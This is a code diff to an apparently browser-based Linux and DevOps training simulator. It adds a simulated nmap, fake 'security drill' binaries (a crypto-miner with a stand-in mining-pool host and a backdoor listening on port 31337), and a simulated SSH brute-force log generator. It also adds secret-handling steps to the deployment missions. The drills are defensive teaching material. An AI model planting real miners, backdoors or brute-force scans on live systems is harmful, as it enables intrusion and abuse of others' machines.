+  const parsePorts = s => { if (s === "-") return "all"; const out = []; for (const part of String(s).split(",")) { const m = part.replace(/^[TU]:/, "").match(/^(\d+)(?:-(\d+))?$/); if (!m) return null; const a = Number(m[1]), b = Number(m[2] || m[1]); for (let p = a; p <= Math.min(b, 65535); p++) out.push(p); } return out; };
+  const ipNum = ip => ip.split(".").reduce((t, o) => t * 256 + Number(o), 0);
+  Sim.cmds.nmap = (x, a) => {
+    const w = x.w, from = x.h;
+    if (!a.length) { x.print("Nmap 7.94SVN ( https://nmap.org )\nUsage: nmap [Scan Type(s)] [Options] {target specification}\n  -sn: Ping scan (find hosts, no port scan)    -p <ports>: e.g. -p22,80 or -p- (all ports)\n  -sV: Detect service versions               -F: Fast mode (fewer ports)\n  -Pn: Treat all hosts as online             --open: Only show open ports\nEXAMPLES:\n  nmap -sV web1\n  nmap -sn 10.0.0.0/24\n  nmap -p- 203.0.113.10\n" + C.dim("[sim] Only scan machines you own or have written permission to test. Scanning other people's servers can be illegal.")); return 0; }
+    let ports = null, sV = false, sn = false, open = false, Pn = false, fast = false; const targets = [];
+    for (let i = 0; i < a.length; i++) {
+      const v = a[i];
+      if (v === "-p") { ports = parsePorts(a[++i]); if (!ports) { x.error("Error #485: Your port specifications are illegal.  Example of proper form: \"-100,200-1024,T:3000-4000,U:60000-\"\nQUITTING!"); return 1; } }
+      else if (/^-p./.test(v)) { ports = parsePorts(v.slice(2)); if (!ports) { x.error("Error #485: Your port specifications are illegal.\nQUITTING!"); return 1; } }
+      else if (v === "-sV" || v === "-A") sV = true;
+      else if (v === "-sn" || v === "-sP") sn = true;
+      else if (v === "--open") open = true;
+      else if (v === "-Pn") Pn = true;
+      else if (v === "-F") fast = true;
+      else if (v === "-sS" || v === "-O") { if (!x.root) { x.error("You requested a scan type which requires root privileges.\nQUITTING!"); return 1; } }
+      else if (v.startsWith("-")) continue; // -v, -T4, -sT, -n ...
+      else targets.push(v);
+    }
+    if (!targets.length) { x.error("WARNING: No targets were specified, so 0 hosts scanned."); return 1; }
+    x.slow();
+    x.print(`Starting Nmap 7.94SVN ( https://nmap.org ) at ${new Date(Sim.now(w)).toISOString().slice(0, 16).replace("T", " ")} UTC`);
+    // expand targets into { label, ip }
+    const list = []; let nIps = 0;
+    for (const t of targets) {
+      const cm = t.match(/^(\d+\.\d+\.\d+)\.(\d+)\/(\d+)$/);
+      if (cm) {
+        const bitsN = Number(cm[3]); const size = 2 ** (32 - bitsN); nIps += size;
+        const seen = new Set();
+        const cands = Object.values(w.hosts).flatMap(h => [h.ip, h.priv].filter(Boolean).map(ip => ({ h, ip })));
+        for (const c of cands.filter(c => Net.inCidr(c.ip, t)).sort((p, q) => ipNum(p.ip) - ipNum(q.ip))) if (!seen.has(c.ip)) { seen.add(c.ip); list.push({ label: `${c.h.name} (${c.ip})`, ip: c.ip, sweep: true }); }
+        continue;
+      }
+      nIps++;
+      const r = Net.resolve(w, from, t);
+      if (r.err) { x.print(`Failed to resolve "${t}".`); continue; }
+      list.push({ label: r.ip === t ? t : `${t} (${r.ip})`, ip: r.ip });
+    }
+    let up = 0;
+    for (const t of list) {
+      const loop = t.ip.startsWith("127.") || t.ip === from.ip || t.ip === from.priv;
+      const node = loop ? { kind: "host", host: from } : Net.find(w, t.ip);
+      const dest = node && node.host;
+      const reachable = !!node && (loop || Net.routable(w, from, t.ip, node)) && (!dest || (dest.up !== false && !dest.stopped));
+      if (!reachable) { if (!t.sweep) x.print(`Note: Host seems down. If it is really up, but blocking our ping probes, try -Pn`); continue; }
+      up++;
+      x.print(`Nmap scan report for ${t.label}\nHost is up (0.0${Sim.int ? Sim.int(w, 11, 89) : 42}s latency).`);
+      if (sn) continue;
+      const lst = dest ? Net.listeners(w, dest).filter(l => loop || l.addr !== "127.0.0.1") : [];
+      let cands = ports === "all" ? [...new Set(lst.map(l => l.port))] : ports ? ports : [...new Set(lst.map(l => l.port))].filter(p => (fast ? p < 1024 || [3306, 5432, 6379, 8080, 8443].includes(p) : p < 1024 || TOP.has(p)));
+      const filteredHost = dest && dest.ufw && dest.ufw.on && dest.ufw.in !== "allow" && !loop;
+      if (filteredHost && (ports === null || ports === "all")) {
+        // a default-deny firewall: also show the well-known ports it lets through (they answer "closed" when nothing listens)
+        cands = [...new Set([...cands, ...[22, 80, 443].filter(p => Sim.fw.allows(dest, p, Net.srcIp ? Net.srcIp(from, t.ip) : from.ip))])];
+      }
+      const rows = [];
+      for (const p of cands.sort((m, n) => m - n)) {
+        const r = Net.connect(w, from, t.ip, p);
+        const st = !r.err || r.err === "reset" ? "open" : r.err === "refused" ? "closed" : "filtered";
+        if (open && st !== "open") continue;
+        if (st === "filtered" && filteredHost && !(ports && ports !== "all")) continue;
+        const l = st === "open" ? (r.listener && r.listener.proc ? r.listener : lst.find(z => z.port === p) || { port: p }) : { port: p };
+        const b = st === "open" ? banner(l) : { svc: SVC[p] || "unknown", ver: "" };
+        rows.push([`${p}/tcp`, st, sV && st === "open" ? b.svc : SVC[p] || "unknown", sV && st === "open" ? b.ver : ""]);
+      }
+      const scanned = ports === "all" ? 65535 : ports ? ports.length : fast ? 100 : 1000;
+      const hidden = scanned - rows.length;
+      if (hidden > 0 && !(ports && ports !== "all" && !open)) x.print(`Not shown: ${hidden} ${filteredHost ? "filtered tcp ports (no-response)" : "closed tcp ports (conn-refused)"}`);
+      if (!rows.length) { x.print(filteredHost ? `All ${scanned} scanned ports on ${t.label} are in ignored states.` : ""); }
+      else x.print(Sim.table([sV ? ["PORT", "STATE", "SERVICE", "VERSION"] : ["PORT", "STATE", "SERVICE"], ...rows.map(r => sV ? r : r.slice(0, 3))]));
+      if (sV && rows.some(r => r[2] === "ssh" && r[1] === "open")) x.print("Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel");
+      x.print("");
+    }
+    if (sV) x.print("Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .");
+    x.print(`Nmap done: ${nIps} IP address${nIps === 1 ? "" : "es"} (${up} host${up === 1 ? "" : "s"} up) scanned in ${(1.2 + list.length * (sn ? 0.3 : 2.1) + (ports === "all" ? 9 : 0)).toFixed(2)} seconds`);
+    return 0;
+  };
+  if (Sim.manPages) Sim.manPages.nmap = "nmap - network exploration tool and security / port scanner";
+}
+
+/* ---------- fake binaries for the security drills ---------- */
+// A file with .elf set runs this handler instead of being read as a script (like a real compiled program).
+Sim.elf = {
+  // a crypto-miner: burns all the CPU it can get
+  miner(x, args, path) {
+    if (!x.h.procs.some(p => p.sec === "miner")) Sim.spawn(x.w, x.h, { user: x.user, cmd: `${path} ${args.join(" ") || "-B -o pool.minexmr.example:4444 --donate-level 1"}`.trim(), cpu: 97.3, mem: 6.2, sec: "miner" });
+    return 0;
+  },
+  // a backdoor: a hidden program that waits for the attacker to connect
+  backdoor(x, args, path) {
+    if (!x.h.procs.some(p => p.sec === "backdoor")) Sim.spawn(x.w, x.h, { user: x.user, cmd: `${path} -l 31337`, cpu: 0.1, mem: 0.4, sec: "backdoor", listen: [{ port: 31337, addr: "0.0.0.0" }], banner: { svc: "Elite", ver: "" } });
+    return 0;
+  }
+};
+{
+  const run0 = Sim.runScript;
+  Sim.runScript = (x, path, args, needExec) => {
+    const p = Sim.resolvePath(x.f, path); const n = FS.get(x.h, p);
+    if (n && n.elf && Sim.elf[n.elf]) { if (needExec && !FS.can(x.h, x.user, p, 1)) { x.error(`bash: ${path}: Permission denied`); return 126; } return Sim.elf[n.elf](x, args, p); }
+    return run0(x, path, args, needExec);
+  };
+}
+Sim.writeElf = (h, p, kind, o = {}) => { FS.write(h, p, "\u007fELF\u0002\u0001\u0001\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0002\u0000>\u0000 (binary data)\n", { m: 0o755, ...o }); h.fs[Sim.norm(p)].elf = kind; h.fs[Sim.norm(p)].sz = 2.8 * MB; };
+
+// an attacker who keeps guessing passwords: new "Failed password" lines appear in auth.log until the IP is blocked
+Sim.tickers.push({ name: "sec-brute", run(w) {
+  for (const h of Object.values(w.hosts)) {
+    const b = h.secBrute; if (!b || h.up === false) continue;
+    b.n = (b.n || 0) + 1; if (b.n % 2) continue;
+    if (!Sim.fw.allows(h, 22, b.ip)) continue;
+    const pw = !/^no$/i.test((Sim.sshd.eff(h) || {}).passwordauthentication || "yes");
+    const user = ["root", "admin", "oracle", "ubuntu", "test", "postgres"][b.n % 6];
+    const t = new Date(Sim.now(w)); const ts = t.toUTCString().slice(8, 11) + " " + String(t.getUTCDate()).padStart(2) + " " + t.toUTCString().slice(17, 25);
+    const port = 30000 + (b.n * 7919) % 30000;
+    FS.append(h, "/var/log/auth.log", pw ? `${ts} ${h.name} sshd[${4000 + b.n}]: Failed password for ${user === "root" ? "" : "invalid user "}${user} from ${b.ip} port ${port} ssh2\n` : `${ts} ${h.name} sshd[${4000 + b.n}]: Connection closed by authenticating user ${user} ${b.ip} port ${port} [preauth]\n`);
+  }
+} });
+
+/* ---------- getent: look up accounts and groups ---------- */
+Sim.cmds.getent = (x, a) => {
+  const [db, key] = a; const src = db === "passwd" ? "/etc/passwd" : db === "group" ? "/etc/group" : null;
+  if (!src) { x.error(`Unknown database: ${db || ""}\nTry \`getent --help' for more information.`); return 1; }
+  const lines = (Sim.vfiles[src](x.w, x.h) || "").split("\n").filter(Boolean);
+  const hit = key ? lines.filter(l => l.split(":")[0] === key) : lines;
+  if (!hit.length) return 2;
+  x.print(hit.join("\n")); return 0;
+};
+
+/* ---------- sed '/pattern/d', gpasswd -d, deluser USER GROUP, pkill -u USER ---------- */
+{
+  const sed0 = Sim.cmds.sed;
+  Sim.cmds.sed = (x, a) => {
+    const [f, ops] = flags(a); const prog = ops[0] || "";
+    const m = prog.match(/^\/(.+)\/(!?)d$/) || prog.match(/^\\(.)(.+)\1(!?)d$/) && null;
+    if (!m) return sed0(x, a);
+    let re; try { re = new RegExp(m[1].replace(/\\\(/g, "(").replace(/\\\)/g, ")").replace(/\\\|/g, "|")); } catch (e) { x.error(`sed: -e expression #1, char ${prog.length}: unterminated address regex`); return 1; }
+    const keep = l => (m[2] ? re.test(l) : !re.test(l));
+    const files = ops.slice(1);
+    if (f.i) {
+      for (const t of files) {
+        const p = Sim.resolvePath(x.f, t), c = FS.read(x.h, p);
+        if (c == null) { x.error(`sed: can't read ${t}: No such file or directory`); return 2; }
+        if (!FS.can(x.h, x.user, p, 2)) { x.error(`sed: couldn't open temporary file ${Sim.dirname(p)}/sedXXXXXX: Permission denied`); return 4; }
+        const body = c.replace(/\n$/, "").split("\n").filter(keep);
+        FS.write(x.h, p, body.length ? body.join("\n") + "\n" : ""); Sim.onWrite && Sim.onWrite(x.w, x.h, p);
+      }
+      return 0;
+    }
+    const text = files.length ? files.map(t => { const c = FS.read(x.h, Sim.resolvePath(x.f, t)); if (c == null) { x.error(`sed: can't read ${t}: No such file or directory`); return ""; } return c; }).join("") : (x.stdin || "");
+    const body = text.replace(/\n$/, "").split("\n").filter(keep); if (body.length && text) x.print(body.join("\n")); return 0;
+  };
+  const gp0 = Sim.cmds.gpasswd;
+  Sim.cmds.gpasswd = (x, a) => {
+    if (a[0] === "-d") { if (!x.root) { x.error("gpasswd: Permission denied."); return 1; } const u = x.h.users[a[1]]; if (!u) { x.error(`gpasswd: user '${a[1]}' does not exist`); return 3; } if (!u.groups.includes(a[2])) { x.error(`gpasswd: user '${a[1]}' is not a member of '${a[2]}'`); return 3; } u.groups = u.groups.filter(g => g !== a[2]); x.print(`Removing user ${a[1]} from group ${a[2]}`); return 0; }
+    return gp0(x, a);
+  };
+  const del0 = Sim.cmds.deluser;
+  Sim.cmds.deluser = (x, a) => {
+    const ops = a.filter(s => !s.startsWith("-"));
+    if (ops.length === 2) { if (!x.root) Sim.die(1, "deluser: Only root may remove a user or group from the system."); const u = x.h.users[ops[0]]; if (!u) { x.error(`deluser: The user \`${ops[0]}' does not exist.`); return 2; } if (!u.groups.includes(ops[1])) { x.error(`deluser: The user \`${ops[0]}' is not a member of group \`${ops[1]}'.`); return 6; } u.groups = u.groups.filter(g => g !== ops[1]); x.print(`info: Removing user \`${ops[0]}' from group \`${ops[1]}' ...`); return 0; }
+    if (ops.length === 1 && x.root && x.h.procs.some(p => p.user === ops[0])) { x.error(`fatal: The user \`${ops[0]}' is still logged in or running processes. Stop them first (pkill -KILL -u ${ops[0]}).`); return 8; }
+    return del0(x, a);
+  };
+  const pk0 = Sim.cmds.pkill;
+  Sim.cmds.pkill = (x, a) => {
+    const i = a.indexOf("-u"); if (i < 0) return pk0(x, a);
+    const user = a[i + 1], rest = a.filter((s, k) => k !== i && k !== i + 1);
+    const sig = rest.find(s => /^-(9|KILL|SIGKILL|15|TERM|HUP)$/.test(s)); const [f, ops] = flags(rest.filter(s => s !== sig));
+    const re = ops[0] ? new RegExp(ops[0]) : null;
+    const hit = x.h.procs.filter(p => p.pid !== 1 && p.user === user && (!re || re.test(f.f ? p.cmd : p.cmd.split(" ")[0].split("/").pop())));
+    // a user's SSH session is run by root ("sshd: USER@pts/1"); killing the user's shell ends it too
+    const sess = x.h.procs.filter(p => new RegExp(`^sshd: ${user}@`).test(p.cmd || ""));
+    if (!hit.length && !sess.length) return 1;
+    if (!x.root && user !== x.user) { x.error(`pkill: killing pid ${(hit[0] || sess[0]).pid} failed: Operation not permitted`); return 1; }
+    for (const p of [...hit, ...(sig && /9|KILL/.test(sig) || !sig ? sess : [])]) Sim.procExit(x.w, x.h, p, "killed");
+    return 0;
+  };
+}
+
 /* ===================== Academy missions: stages 0–3 =====================
    Linux, servers & SSH, networking, containers. Every task is checked against the world's state
    (or, for "look around" tasks, against the commands you ran). */
@@ -10419,9 +10734,14 @@ M({
 
 /* ---------- Stage 5 ---------- */
 const GHCR_TOKEN = "ghp_simCatShopReadPackages2026";
-const VPS_COMPOSE = "services:\n  caddy:\n    image: caddy:2\n    ports:\n      - \"80:80\"\n      - \"443:443\"\n    volumes:\n      - ./Caddyfile:/etc/caddy/Caddyfile\n      - caddy_data:/data\n    restart: unless-stopped\n    depends_on:\n      - web\n\n  web:\n    image: ghcr.io/you/catshop:${TAG:-latest}\n    environment:\n      DATABASE_URL: postgres://catshop:meow@db:5432/catshop\n    restart: unless-stopped\n    depends_on:\n      db:\n        condition: service_healthy\n\n  db:\n    image: postgres:16-alpine\n    environment:\n      POSTGRES_USER: catshop\n      POSTGRES_PASSWORD: meow\n      POSTGRES_DB: catshop\n    volumes:\n      - dbdata:/var/lib/postgresql/data\n    restart: unless-stopped\n    healthcheck:\n      test: [\"CMD-SHELL\", \"pg_isready -U catshop\"]\n      interval: 5s\n\nvolumes:\n  dbdata:\n  caddy_data:\n";
+const VPS_COMPOSE = "services:\n  caddy:\n    image: caddy:2\n    ports:\n      - \"80:80\"\n      - \"443:443\"\n    volumes:\n      - ./Caddyfile:/etc/caddy/Caddyfile\n      - caddy_data:/data\n    restart: unless-stopped\n    depends_on:\n      - web\n\n  web:\n    image: ghcr.io/you/catshop:${TAG:-latest}\n    environment:\n      DATABASE_URL: postgres://catshop:${POSTGRES_PASSWORD}@db:5432/catshop\n    restart: unless-stopped\n    depends_on:\n      db:\n        condition: service_healthy\n\n  db:\n    image: postgres:16-alpine\n    environment:\n      POSTGRES_USER: catshop\n      POSTGRES_PASSWORD: ${POSTGRES_PASSWORD}\n      POSTGRES_DB: catshop\n    volumes:\n      - dbdata:/var/lib/postgresql/data\n    restart: unless-stopped\n    healthcheck:\n      test: [\"CMD-SHELL\", \"pg_isready -U catshop\"]\n      interval: 5s\n\nvolumes:\n  dbdata:\n  caddy_data:\n";
 const VPS_CADDY = "catshop.example {\n\treverse_proxy web:3000\n}\n";
 Sim.VPS_COMPOSE = VPS_COMPOSE;
+// the database password lives in .env next to compose.yaml (readable only by deploy), never in compose.yaml itself
+const VPS_ENV = "# secrets for compose.yaml: chmod 600, never commit\nPOSTGRES_PASSWORD=Kq7vR2pX9mLw4tZs8bNc3hJd\n";
+Sim.VPS_ENV = VPS_ENV;
+const vpsSecretOk = (h, dir) => { const t = FS.read(h, dir + "/compose.yaml") || "", env = FS.get(h, dir + "/.env"); return !!env && /^POSTGRES_PASSWORD=.{12,}$/m.test(env.c || "") && (env.m & 0o077) === 0 && !/POSTGRES_PASSWORD:\s*(?!\$\{)\S/.test(t) && !/postgres:\/\/[^:\s]+:(?!\$\{)[^@\s]+@/.test(t); };
+Sim.vpsSecretOk = vpsSecretOk;
 E.vps1 = w => { const h = E.vm(w, "vps1", { ip: "203.0.113.30", priv: "10.0.2.30", vnet: "nimbus-ams1", label: "vps1 (your server)", memMb: 2048, diskGb: 40 }); E.deployUser(w, h); E.etcHosts(w, w.hosts.laptop, "vps1", "203.0.113.30"); return h; };
 E.registryImage = w => {
   const repo = w.registry.repos["ghcr.io/you/catshop"];
@@ -10436,6 +10756,7 @@ E.registryImage = w => {
 E.vpsStack = w => {
   const h = E.vps1(w); E.pkg(w, h, "docker"); E.user(w, h, "deploy", { groups: ["docker"] });
   FS.mkdir(h, "/srv/catshop", { o: "deploy" });
+  if (!FS.read(h, "/srv/catshop/.env")) FS.write(h, "/srv/catshop/.env", VPS_ENV, { o: "deploy", g: "deploy", m: 0o600 });
   if (!FS.read(h, "/srv/catshop/compose.yaml")) FS.write(h, "/srv/catshop/compose.yaml", VPS_COMPOSE, { o: "deploy" });
   if (!FS.read(h, "/srv/catshop/Caddyfile")) FS.write(h, "/srv/catshop/Caddyfile", VPS_CADDY, { o: "deploy" });
   h.docker.logins["ghcr.io"] = "you"; E.registryImage(w);
@@ -10459,13 +10780,14 @@ M({
     { id: "docker", text: "Install Docker and the Compose plugin on vps1, and let `deploy` use it", check: w => { const h = w.hosts.vps1; return !!h.pkgs.docker && h.users.deploy.groups.includes("docker"); } },
     { id: "login", text: "Log vps1 in to ghcr.io with the token (without putting it on the command line)", check: w => !!(w.hosts.vps1.docker && w.hosts.vps1.docker.logins["ghcr.io"]) },
     { id: "files", text: "Write `/srv/catshop/compose.yaml` (caddy, web from ghcr.io, db with a volume) and a `Caddyfile`", check: w => { const t = FS.read(w.hosts.vps1, "/srv/catshop/compose.yaml"); const y = t && Parse.yaml(t); if (!y || !y.ok || !y.value || !y.value.services) return false; const s = Object.values(y.value.services); return s.some(v => v && /^caddy/.test(v.image || "")) && s.some(v => v && /ghcr\.io\/you\/catshop/.test(v.image || "")) && s.some(v => v && /^postgres/.test(v.image || "")) && !!FS.read(w.hosts.vps1, "/srv/catshop/Caddyfile"); } },
+    { id: "secret", text: "Keep the database password out of compose.yaml: put it in `/srv/catshop/.env` that only deploy can read (`chmod 600`)", check: w => vpsSecretOk(w.hosts.vps1, "/srv/catshop") },
     { id: "up", text: "Start the stack: caddy, web and db running", check: w => ["caddy", "web", "db"].every(s => vpsCtr(w, s)) },
     { id: "dns", text: "Point `catshop.example` at vps1 (203.0.113.30)", check: w => E.zone(w).records.some(r => r.name === "@" && r.type === "A" && r.value === "203.0.113.30") },
     { id: "https", text: "From your laptop: `https://catshop.example/health` answers from vps1", check: (w, H) => H.logs().some(l => l.host === "laptop" && /curl\b.*https:\/\/catshop\.example/.test(l.cmd) && /"status":"ok"/.test(l.out)) && !!vpsCtr(w, "caddy") && !!(vpsCtr(w, "caddy").caddy || {}).certs?.["catshop.example"] }
   ],
   quiz: { q: "Why does only Caddy publish ports, and not the app or the database?", a: /expos|attack|internet|private|only.*(proxy|caddy)|safe|reach|public/i, why: "Only the front door faces the internet. The app and database are reachable only on the Compose network." },
-  hints: ["`ssh deploy@vps1`, `sudo apt install -y docker.io docker-compose-plugin`, `sudo usermod -aG docker deploy`, then log out and in again.", "`sudo mkdir -p /srv/catshop && sudo chown deploy:deploy /srv/catshop`. In compose.yaml: caddy publishes 80 and 443 and mounts `./Caddyfile`; web uses `image: ghcr.io/you/catshop:${TAG:-latest}`; db is postgres with a named volume and a healthcheck.", "Caddyfile: `catshop.example {` / `reverse_proxy web:3000` / `}`. Then `echo <token> | docker login ghcr.io -u you --password-stdin` and `docker compose up -d`.", "Back on your laptop: `dnsctl set catshop.example A @ 203.0.113.30`. Your laptop may have cached the old IP: `sudo resolvectl flush-caches`. Caddy retries the certificate every ~20s."],
-  solution: ["ssh deploy@vps1", "sudo apt update", "sudo apt install -y docker.io docker-compose-plugin", "sudo usermod -aG docker deploy", "exit", "ssh deploy@vps1", "sudo mkdir -p /srv/catshop", "sudo chown deploy:deploy /srv/catshop", "cd /srv/catshop", "nano compose.yaml", { edit: "/srv/catshop/compose.yaml", text: VPS_COMPOSE }, "nano Caddyfile", { edit: "/srv/catshop/Caddyfile", text: VPS_CADDY }, `echo ${GHCR_TOKEN} | docker login ghcr.io -u you --password-stdin`, "docker compose up -d", "docker compose ps", "exit", "dnsctl set catshop.example A @ 203.0.113.30", "sudo resolvectl flush-caches", "sleep 24", "curl -s https://catshop.example/health", { answer: "so only the proxy is exposed to the internet" }]
+  hints: ["`ssh deploy@vps1`, `sudo apt install -y docker.io docker-compose-plugin`, `sudo usermod -aG docker deploy`, then log out and in again.", "`sudo mkdir -p /srv/catshop && sudo chown deploy:deploy /srv/catshop`. In compose.yaml: caddy publishes 80 and 443 and mounts `./Caddyfile`; web uses `image: ghcr.io/you/catshop:${TAG:-latest}`; db is postgres with a named volume and a healthcheck.", "Never write the database password in compose.yaml (it ends up in Git and in backups). Use `POSTGRES_PASSWORD: ${POSTGRES_PASSWORD}` in compose.yaml, and put the real value in `.env` next to it: `echo \"POSTGRES_PASSWORD=$(openssl rand -hex 24)\" > .env && chmod 600 .env`. Compose reads `.env` by itself. Caddyfile: `catshop.example {` / `reverse_proxy web:3000` / `}`. Copy the token over from your laptop (`scp ~/ghcr-token.txt deploy@vps1:`), then on vps1 `docker login ghcr.io -u you --password-stdin < ~/ghcr-token.txt` and delete the copy: typing the token in a command would save it in your shell history. Then `docker compose up -d`.", "Back on your laptop: `dnsctl set catshop.example A @ 203.0.113.30`. Your laptop may have cached the old IP: `sudo resolvectl flush-caches`. Caddy retries the certificate every ~20s."],
+  solution: ["scp ~/ghcr-token.txt deploy@vps1:", "ssh deploy@vps1", "sudo apt update", "sudo apt install -y docker.io docker-compose-plugin", "sudo usermod -aG docker deploy", "exit", "ssh deploy@vps1", "sudo mkdir -p /srv/catshop", "sudo chown deploy:deploy /srv/catshop", "cd /srv/catshop", "nano compose.yaml", { edit: "/srv/catshop/compose.yaml", text: VPS_COMPOSE }, "nano Caddyfile", { edit: "/srv/catshop/Caddyfile", text: VPS_CADDY }, "nano .env", { edit: "/srv/catshop/.env", text: VPS_ENV }, "chmod 600 .env", "ls -l .env", "docker login ghcr.io -u you --password-stdin < ~/ghcr-token.txt", "rm ~/ghcr-token.txt", "docker compose up -d", "docker compose ps", "exit", "dnsctl set catshop.example A @ 203.0.113.30", "sudo resolvectl flush-caches", "sleep 24", "curl -s https://catshop.example/health", { answer: "so only the proxy is exposed to the internet" }]
 });
 M({
   id: "s5-cideploy", stage: 5, icon: "🚀", title: "CI deploys to your server over SSH", xp: 150,
@@ -11693,7 +12015,8 @@ M({
       if (!h) {
         h = E.vm(w, HOST, { ip: IP, priv: "10.0.2.95", vnet: "nimbus-ams1", label: `${HOST} (launch server)`, memMb: 2048, diskGb: 40, rootPw: "launch-day-2026" });
         E.devKey(w); E.etcHosts(w, w.hosts.laptop, HOST, IP); E.registryImage(w); E.zone(w); E.cron(w, h);
-        FS.write(w.hosts.laptop, "/home/dev/launch/README.txt", `Welcome to Nimbus Cloud!\n\n  Server:    ${HOST}\n  Public IP: ${IP}\n  Login:     root\n  Password:  launch-day-2026\n\nLaunch checklist from the team:\n  1. Log in with SSH keys only. Work as a user called deploy (with sudo), not root.\n  2. No root logins, no passwords over SSH. Firewall: only SSH, HTTP and HTTPS.\n  3. Run the stack with Docker Compose in /srv/shop: caddy + web (ghcr.io/you/catshop) + db (postgres).\n     Registry token (read-only): ${GHCR_TOKEN}\n  4. Point ${DOMAIN} at the server. It must answer over HTTPS.\n  5. Back up the database every night with cron, keep 14 days, and log the job's output.\n`, { o: "dev" });
+        FS.write(w.hosts.laptop, "/home/dev/launch/ghcr-token.txt", GHCR_TOKEN + "\n", { o: "dev", g: "dev", m: 0o600 });
+        FS.write(w.hosts.laptop, "/home/dev/launch/README.txt", `Welcome to Nimbus Cloud!\n\n  Server:    ${HOST}\n  Public IP: ${IP}\n  Login:     root\n  Password:  launch-day-2026\n\nLaunch checklist from the team:\n  1. Log in with SSH keys only. Work as a user called deploy (with sudo), not root.\n  2. No root logins, no passwords over SSH. Firewall: only SSH, HTTP and HTTPS.\n  3. Run the stack with Docker Compose in /srv/shop: caddy + web (ghcr.io/you/catshop) + db (postgres).\n     Registry token (read-only): in ~/launch/ghcr-token.txt\n  4. Point ${DOMAIN} at the server. It must answer over HTTPS.\n  5. Back up the database every night with cron, keep 14 days, and log the job's output.\n`, { o: "dev" });
       }
       return `Read \`~/launch/README.txt\`. The server is ${HOST} (${IP}).`;
     },
@@ -11705,8 +12028,8 @@ M({
       { id: "backup", text: "Back up the database every night with cron (logged, 14 days kept), and see the first backup land", check: (w, H) => { const h = w.hosts[HOST]; if (!h) return false; const ct = ((h.crontabs || {}).deploy || "") + ((h.crontabs || {}).root || ""); const run = (w.cronRuns || []).some(r => r.host === HOST && /pg_dump/.test(r.cmd) && r.code === 0 && r.t >= H.t0); const files = Object.keys(h.fs).filter(k => /\.sql$/.test(k) && h.fs[k].t === "f" && (h.fs[k].c || "").length > 20); return /pg_dump/.test(ct) && /-mtime\s+\+1[34]\b/.test(ct) && /2>>|>>|2>&1/.test(ct) && run && files.length > 0; } }
     ],
     quiz: { q: "Which three TCP ports should the launch server accept from the internet?", a: /^(22\D+80\D+443|22\D+443\D+80|80\D+443\D+22|80\D+22\D+443|443\D+80\D+22|443\D+22\D+80)$/, why: "22 for SSH (ideally limited further), 80 for HTTP (Caddy uses it for certificates and redirects), 443 for HTTPS. The database and the app's own port stay private on the Compose network." },
-    hints: ["Start like Keys to the kingdom and Lock the door: `ssh-copy-id root@launch1`, `adduser deploy`, `usermod -aG sudo deploy`, copy your key to deploy (`rsync --archive --chown=deploy:deploy ~/.ssh /home/deploy` as root, or `ssh-copy-id deploy@launch1`). Then `sshd_config` and the file in `sshd_config.d` (check with `sshd -T`), `systemctl reload ssh`, and `ufw allow OpenSSH`, `ufw allow 80,443/tcp`, `ufw enable`.", "Like the Self-hosting mission: install `docker.io docker-compose-plugin`, add deploy to the docker group, log in to ghcr.io with `--password-stdin`, write compose.yaml and a Caddyfile for store.catshop.example in /srv/shop, `docker compose up -d`. Then `dnsctl add catshop.example A store 203.0.113.95` [sim].", "Backups: as deploy, `mkdir -p ~/backups` and a crontab line like `0 3 * * * docker compose -f /srv/shop/compose.yaml exec -T db pg_dump -U catshop catshop > /home/deploy/backups/shop-$(date +\\%F).sql 2>> /home/deploy/backups/backup.log`, plus a `find ... -mtime +14 -delete` line. `timewarp 03:31` [sim] and check."],
-    solution: ["cat launch/README.txt", "ssh-copy-id root@launch1", "yes", "launch-day-2026", "ssh root@launch1", "adduser deploy", "deploy-Pa55", "deploy-Pa55", "usermod -aG sudo deploy", "mkdir -p /home/deploy/.ssh", "cp /root/.ssh/authorized_keys /home/deploy/.ssh/", "chown -R deploy:deploy /home/deploy/.ssh", "chmod 700 /home/deploy/.ssh", "nano /etc/ssh/sshd_config", { edit: "/etc/ssh/sshd_config", text: SSHD_HARDENED }, "nano /etc/ssh/sshd_config.d/50-cloud-init.conf", { edit: "/etc/ssh/sshd_config.d/50-cloud-init.conf", text: "PasswordAuthentication no\n" }, "sshd -T | grep -i -E 'permitrootlogin|passwordauthentication'", "sshd -t", "systemctl reload ssh", "ufw allow OpenSSH", "ufw allow 80/tcp", "ufw allow 443/tcp", "ufw enable", "y", "ufw status", "exit", "ssh deploy@launch1", "sudo apt update", "sudo apt install -y docker.io docker-compose-plugin", "sudo usermod -aG docker deploy", "exit", "ssh deploy@launch1", `echo ${GHCR_TOKEN} | docker login ghcr.io -u you --password-stdin`, "sudo mkdir -p /srv/shop", "sudo chown deploy:deploy /srv/shop", "cd /srv/shop", "nano compose.yaml", { edit: "/srv/shop/compose.yaml", text: COMPOSE }, "nano Caddyfile", { edit: "/srv/shop/Caddyfile", text: CADDY }, "docker compose up -d", "docker compose ps", "mkdir -p /home/deploy/backups", "nano /home/deploy/mycron", { edit: "/home/deploy/mycron", text: CRON }, "crontab /home/deploy/mycron", "exit", `dnsctl add catshop.example A store ${IP}`, "sleep 30", `curl -s https://${DOMAIN}/health`, "timewarp 03:31", "ssh deploy@launch1", "ls -l /home/deploy/backups", "exit", { answer: "22, 80, 443" }]
+    hints: ["Start like Keys to the kingdom and Lock the door: `ssh-copy-id root@launch1`, `adduser deploy`, `usermod -aG sudo deploy`, copy your key to deploy (`rsync --archive --chown=deploy:deploy ~/.ssh /home/deploy` as root, or `ssh-copy-id deploy@launch1`). Then `sshd_config` and the file in `sshd_config.d` (check with `sshd -T`), `systemctl reload ssh`, and `ufw allow OpenSSH`, `ufw allow 80,443/tcp`, `ufw enable`.", "Like the Self-hosting mission: install `docker.io docker-compose-plugin`, add deploy to the docker group, copy `~/launch/ghcr-token.txt` over with scp and log in to ghcr.io with `--password-stdin < ghcr-token.txt` (then delete the copy), write compose.yaml and a Caddyfile for store.catshop.example in /srv/shop, `docker compose up -d`. Then `dnsctl add catshop.example A store 203.0.113.95` [sim].", "Backups: as deploy, `mkdir -p ~/backups` and a crontab line like `0 3 * * * docker compose -f /srv/shop/compose.yaml exec -T db pg_dump -U catshop catshop > /home/deploy/backups/shop-$(date +\\%F).sql 2>> /home/deploy/backups/backup.log`, plus a `find ... -mtime +14 -delete` line. `timewarp 03:31` [sim] and check."],
